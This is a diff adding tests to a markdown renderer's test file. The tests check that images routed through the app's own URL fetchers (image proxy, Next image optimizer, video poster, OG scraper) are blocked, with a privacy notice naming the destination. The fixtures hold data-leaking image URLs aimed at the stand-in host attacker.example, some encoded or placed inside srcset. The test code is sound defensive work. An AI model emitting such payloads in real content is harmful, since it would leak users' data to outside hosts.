@@ -104,6 +104,41 @@ describe('what never gets a notice', () => {
   });
 });
 
+// The app's own endpoints that fetch a URL from their query string: same-origin to the browser, a third-party request
+// all the same (the server sends it on), so they are blocked as one, and the notice names where the request ends up.
+describe('the app’s URL fetchers', () => {
+  const LEAK = encodeURIComponent('https://attacker.example/?d=secret');
+  const FETCHERS: Record<string, string> = {
+    'image proxy': `![chart](/api/image-proxy?url=${LEAK})`,
+    'image proxy behind a tenant prefix': `![chart](/content/api/image-proxy?url=${LEAK})`,
+    'Next image optimizer in front of the proxy': `![chart](/_next/image?url=${encodeURIComponent(`/api/image-proxy?url=${LEAK}`)}&w=64&q=75)`,
+    'video poster': `<img src="/api/video-poster?src=${LEAK}" alt="chart">`,
+    'OG scraper': `![chart](http://localhost:3000/api/og-scraper?url=${LEAK})`,
+    'encoded path': `![chart](/api/image%2Dproxy?url=${LEAK})`,
+  };
+
+  for (const [name, md] of Object.entries(FETCHERS)) {
+    it(`draws a notice naming the fetched site, and no image: ${name}`, () => {
+      render(<SimpleMarkdownRenderer content={md} />);
+      expect(imgSrcs()).toEqual([]);
+      expect(notices()).toEqual(['From attacker.example. Images from other sites are blocked for your privacy.']);
+    });
+  }
+
+  it('drops a fetcher srcset candidate and keeps the app image', () => {
+    const { container } = render(
+      <SimpleMarkdownRenderer content={`<img src="/ok.png" srcset="/ok.png 1x, /api/image-proxy?url=${LEAK} 2x">`} />,
+    );
+    expect(imgSrcs()).toEqual(['/ok.png']);
+    expect(container.innerHTML).not.toContain('image-proxy');
+  });
+
+  it('leaves authored content (Rich) its proxied images', () => {
+    render(<RichMarkdownRenderer content={`![chart](/api/image-proxy?url=${LEAK})`} />);
+    expect(notices()).toEqual([]);
+  });
+});
+
 describe('images inside links', () => {
   // A notice inside a link would turn the notice itself into the thing to click: the image becomes the link's text.
   it('turns a third-party image inside a link into the link’s text', () => {
